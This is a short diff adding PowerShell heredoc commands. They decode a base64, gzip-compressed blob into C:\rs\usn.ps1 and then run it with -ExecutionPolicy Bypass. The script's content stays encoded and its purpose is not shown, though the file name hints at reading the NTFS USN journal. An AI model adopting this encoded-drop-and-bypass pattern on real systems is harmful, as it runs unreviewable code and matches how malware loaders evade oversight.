@@ -1,0 +1,8 @@
+bez-zrzutu
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\usn.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICPgwOGsCA3Vzbi5wczEAzVT/bts2EP7fT3EQVEhqJNW/knY2BCRL2s1omxRxugFzjIKRzzEbmlRJKrXr+EH6Pn2wHSVndjIU64D9MQMyKfL03Xd3353/Umulj3LLlXyncYoaZY5ZcKyk5bLEoOFbeutdanNZGpkUWl2xoA/nOFe3mAwsziE5x7zUBiF5pXSO4FtIXh5Bsw+n+Hlj4v4vlgXCCdeYW6WXzuwOzkqbnJZC/IOt59vLqffAfjQ4S19xgeNe73fNLR4JcYELGzrTIrUL68UBu8qDqHE0mSQV3mHQKA2X1zBcGvLR331Jz0uKeI7pQFrUqhiivuU5mn6jKK8Ez8FYZmnJBTMGXq9GJ0IM5oXS5PEGtUTRaacTIbz4eMb0EG22WdP3kudqgjHt3zBjq4RnVpcYjR9CE3sCAiLwzmo41sgsughDY7UjKuOSSwusXky8MSzq97xepvfHNup/l+N3PF8pJeBYKIO/MjkhxxuoWdRfN4LDhs+EyMKpKS0XQGqATyXq5UdVasnow14EyUfFJQRACvEloWYjjde4oBq9ZTafhQ4hDk7pBt4beWme9ugJm4tRM/mJJdPxXhRE6S9alYUZtcbpb0yU2JiWstInUOpt6BfRCnZJUJ4mE2YZ+AUJZIiCNJMM65QF5OXuHJlRMtiyu6NnvYXdBBD6U63mBP4Iexsf5ObWpUxbussq87979MLpXaW/yHOensAK/EXmf0jfcEktYgrBLQSxyxCFPd6jZO3RrvXXrjuGtaOnyLlL2QzFBIi3P2XCYOxX0lmBl2UZWP1lOWcSe1CZeQ34dzVyIWQjavZb1JaqdKGo5Afd8D8oW9w6iIjOLDsMoz7waR2IS+99YIWLqu7seNu1ZOHP9rLRa/K+0wN+EY+cwDvtcbvVfd590Tnovoifx6Nao2T8B7Vt3Imbi2a7Wf0e3UWw7oNX5rPPS0vTZ+ZRkrdkuCPTStPODzHkOcuFcYp7dq0ZtZ33dJi0kv2k0072u/u98GwQhceDyA9d4PxJO1oFb4M1UgFXwXmwjjx49mlnnDlqG8ytnw12Tz9G/1HUBgD4JtuZlGcFygcT0h2QGKsJSiu1yqTaxyekajqi0vkmrY5+XloMD/b3fF4fnnBT0Khw1fUKBTda3ZTgcw/69x1V66ti8X9Spau7P9v05uhW8cm4VtvO5PM/1HL5wuY3kn/7atF7FBah/AmzXIbKPQcAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\usn.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\usn.ps1').Length
+XX
+ps <<XX
+powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\usn.ps1 2>&1 | Out-String -Width 300
+XX
